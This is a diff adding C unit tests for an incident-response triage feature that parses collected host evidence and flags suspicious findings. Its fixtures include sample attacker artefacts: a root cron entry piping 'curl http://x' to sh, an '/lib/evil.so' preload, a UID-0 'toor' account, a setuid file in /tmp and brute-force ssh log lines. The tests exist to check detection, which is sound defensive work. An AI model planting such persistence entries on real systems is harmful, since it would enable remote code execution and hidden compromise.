@@ -16,6 +16,7 @@
 #include "nettools.h"
 #include "nmapxml.h"
 #include "evidence.h"
+#include "ir.h"
 #include "hosts.h"
 #include "inventory.h"
 #include "netcalc.h"
@@ -4245,6 +4246,143 @@ static void test_nmapxml(void)
           !nm_in_list("x", 1) && !nm_in_list("", 1), "lists");
 }
 
+static IrPart *ir_make(IrParts *p, const char *name, const char *data)
+{
+    p->items = xrealloc(p->items, (p->len + 1) * sizeof *p->items);
+    IrPart *x = &p->items[p->len++];
+    p->cap = p->len;
+    memset(x, 0, sizeof *x);
+    snprintf(x->name, sizeof x->name, "%s", name);
+    x->data = xstrdup(data);
+    x->len = strlen(data);
+    x->whole = 1;
+    return x;
+}
+
+static int ir_says(const StrVec *v, const char *what)
+{
+    for (size_t i = 0; i < v->len; i++)
+        if (strstr(v->items[i], what))
+            return 1;
+    return 0;
+}
+
+static void test_ir(void)
+{
+    /* the script: every piece but the histories, quoted for sh */
+    StrVec only = {0};
+    Buf s = {0};
+    ir_script("tok", 7, &only, 0, &s);
+    CHECK(strstr(s.s, "\npiece clock '") && strstr(s.s, "\npiece logs '"), "ir script: pieces");
+    CHECK(!strstr(s.s, "piece shell-history"), "ir script: no history unless asked");
+    CHECK(strstr(s.s, "D=7;") != NULL, "ir script: days");
+    buf_free(&s);
+    ir_script("tok", 7, &only, 1, &s);
+    CHECK(strstr(s.s, "piece shell-history") != NULL, "ir script: --history");
+    buf_free(&s);
+    sv_push(&only, xstrdup("clock"));
+    ir_script("tok", 7, &only, 0, &s);
+    CHECK(strstr(s.s, "piece clock") && !strstr(s.s, "piece users-now"), "ir script: --only");
+    buf_free(&s);
+    sv_free(&only);
+    CHECK(ir_piece_ok("auth") && !ir_piece_ok("nope"), "ir piece names");
+
+    /* what came back: a banner, a forged marker, a NUL, one cut short */
+    static const char got[] = "Welcome\n\nT0K begin clock\n12\nxx end clock\n\nT0K end clock\n"
+                              "\nT0K begin preload\na\0b\nT0K end preload\n"
+                              "\nT0K begin auth\nhalf";
+    IrParts p = {0};
+    ir_parse(got, sizeof got - 1, "T0K", &p);
+    CHECK(p.len == 3, "ir parse: 3 pieces (%zu)", p.len);
+    const IrPart *c = ir_part(&p, "clock");
+    CHECK(c && c->whole && !strcmp(c->data, "12\nxx end clock\n"), "ir parse: forged marker kept");
+    c = ir_part(&p, "preload");
+    CHECK(c && c->len == 3 && !memcmp(c->data, "a\0b", 3), "ir parse: a NUL");
+    c = ir_part(&p, "auth");
+    CHECK(c && !c->whole && !strcmp(c->data, "half"), "ir parse: cut short");
+    ir_parts_free(&p);
+
+    /* worth a look */
+    ir_make(&p, "clock", "1000100\n");
+    ir_make(&p, "executables",
+            "10\t0\t/usr/bin/bash\tbash \n11\t0\t/tmp/x`y\t./x \n12\t0\t/usr/bin/a (deleted)\ta\n"
+            "13\t0\t/memfd:z (deleted)\tz\nbroken\n\t\t\n");
+    ir_make(&p, "preload", "\n/lib/evil.so\n");
+    ir_make(&p, "accounts", "root:x:0:0::/root:/bin/sh\nbob:x:1000:0::/:/bin/sh\ntoor:x:0:0::/:/bin/sh\n"
+                            "-- groups\nwheel:x:0:\n");
+    ir_make(&p, "scheduled", "-- /etc/cron.d/a\n# curl x\n* * * * * root curl http://x|sh\n"
+                             "0 1 * * * root /usr/bin/true\n-- at\n/tmp/ \n");
+    ir_make(&p, "ssh-keys", "recent\t2026-12-20 10:00\t/home/a/.ssh/authorized_keys\n");
+    ir_make(&p, "setuid", "4755\troot:root\t2026-01-01\t/usr/bin/su\n4755\troot:root\t2026-12-01\t/tmp/s\n"
+                          "4755\troot:root\t2026-12-01\t/tmp/s\n");
+    Buf a = {0};
+    for (int i = 0; i < 12; i++)
+        buf_adds(&a, "2026-12-21T01:00:00+0000 h sshd-session[9]: Failed password for invalid user "
+                     "x from 9.9.9.9 from 203.0.113.5 port 4 ssh2\n");
+    buf_adds(&a, "2026-12-21T01:05:00+0000 h sshd[9]: Accepted password for bob from 203.0.113.5 port 5 "
+                 "ssh2\n2026-12-21T01:06:00+0000 h sshd[9]: Accepted publickey for ann from 10.0.0.1 "
+                 "port 5 ssh2\n2026-12-21T01:06:00+0000 h sshd[9]: Accepted for from \n");
+    ir_make(&p, "auth", a.s);
+    buf_free(&a);
+    StrVec v = {0};
+    ir_triage(&p, 1000000, &v);
+    CHECK(ir_says(&v, "100 seconds ahead"), "ir: the clock");
+    CHECK(ir_says(&v, "process 11 runs from a scratch folder: `/tmp/x?y`, as `./x`"), "ir: /tmp");
+    CHECK(ir_says(&v, "process 12 runs a file since deleted"), "ir: deleted");
+    CHECK(ir_says(&v, "process 13 runs from memory"), "ir: memfd");
+    CHECK(!ir_says(&v, "process 10"), "ir: an ordinary process");
+    CHECK(ir_says(&v, "`/lib/evil.so`"), "ir: ld.so.preload");
+    CHECK(ir_says(&v, "account `toor`") && !ir_says(&v, "`bob` has") && !ir_says(&v, "wheel"),
+          "ir: user ID 0");
+    CHECK(ir_says(&v, "curl http://x|sh") && !ir_says(&v, "# curl"), "ir: cron");
+    CHECK(ir_says(&v, "/home/a/.ssh/authorized_keys"), "ir: keys");
+    int suids = 0;
+    for (size_t i = 0; i < v.len; i++)
+        suids += strstr(v.items[i], "setuid") != NULL;
+    CHECK(suids == 1, "ir: setuid in /tmp, once (%d)", suids);
+    CHECK(ir_says(&v, "accepted for `bob` from `203.0.113.5` after 12 failed"),
+          "ir: a login after failures, a forged address not believed");
+    CHECK(ir_says(&v, "12 failed ssh logins, from 1 address with 10 or more"), "ir: failures");
+    CHECK(!ir_says(&v, "10.0.0.1"), "ir: an ordinary login");
+    sv_free(&v);
+    ir_parts_free(&p);
+    ir_make(&p, "clock", "1000003\n");
+    ir_triage(&p, 1000000, &v);
+    CHECK(v.len == 0, "ir: nothing (%zu)", v.len);
+    ir_parts_free(&p);
+
+    /* many of a kind: the first ones and how many more */
+    Buf many = {0};
+    for (int i = 0; i < 30; i++)
+        buf_adds(&many, "5\t0\t/tmp/a\ta\n");
+    ir_make(&p, "executables", many.s);
+    buf_free(&many);
+    ir_triage(&p, 0, &v);
+    CHECK(v.len == 9 && ir_says(&v, "22 more like that"), "ir: many (%zu)", v.len);
+    sv_free(&v);
+    ir_parts_free(&p);
+
+    char st[24];
+    CHECK(ir_stamp("2026-12-22 14:05", st, sizeof st) == 0 && !strcmp(st, "2026-12-22T14:05:00Z"),
+          "ir stamp");
+    CHECK(ir_stamp("2026-12-22T14:05:09Z", st, sizeof st) == 0 && !strcmp(st, "2026-12-22T14:05:09Z"),
+          "ir stamp, whole");
+    CHECK(ir_stamp("2026-02-30 14:05", st, sizeof st) && ir_stamp("2026-12-22", st, sizeof st) &&
+          ir_stamp("2026-12-22 24:00", st, sizeof st) && ir_stamp("2026-12-22 14:05x", st, sizeof st) &&
+          ir_stamp("2025-02-29 01:00", st, sizeof st), "ir stamp, bad ones");
+    char *t = ir_timeline_add("# T\n\n- 2026-12-22T10:00:00Z a\n  more\n- 2026-12-22T12:00:00Z b\n\nend\n",
+                              "2026-12-22T11:00:00Z", "mid\nx");
+    CHECK(!strcmp(t, "# T\n\n- 2026-12-22T10:00:00Z a\n  more\n- 2026-12-22T11:00:00Z mid x\n"
+                     "- 2026-12-22T12:00:00Z b\n\nend\n"), "timeline, between (%s)", t);
+    free(t);
+    t = ir_timeline_add("- 2026-12-22T10:00:00Z a\n\nend", "2026-12-22T11:00:00Z", "z");
+    CHECK(!strcmp(t, "- 2026-12-22T10:00:00Z a\n- 2026-12-22T11:00:00Z z\n\nend"), "timeline, last (%s)", t);
+    free(t);
+    t = ir_timeline_add("# T", "2026-12-22T11:00:00Z", "z");
+    CHECK(!strcmp(t, "# T\n- 2026-12-22T11:00:00Z z\n"), "timeline, first (%s)", t);
+    free(t);
+}
+
 static void test_evidence(void)
 {
     char h[65];
@@ -4309,6 +4447,7 @@ int main(void)
     test_nettools();
     test_nmapxml();
     test_evidence();
+    test_ir();
     test_certs();
     test_xlsx();
     test_dbs();
